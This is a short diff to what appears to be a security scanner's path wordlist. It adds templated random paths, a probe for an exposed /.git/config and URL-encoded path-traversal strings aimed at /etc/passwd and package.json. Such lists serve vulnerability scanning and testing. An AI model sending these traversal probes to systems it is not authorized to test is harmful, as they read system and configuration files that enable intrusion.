@@ -71,3 +71,7 @@
 /wp-content/uploads/{{logname}}.log
 /api/app-icons/..%2F..%2F..%2F..%2Fetc%2Fpasswd
 /signalk/v2/api/resources/routes/..%2F..%2F..%2F..%2Fpackage.json
+/{{to_lower(rand_text_alpha(8))}}
+/.git/config
+/{{rand_base(8)}}
+/{{proxy}}/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
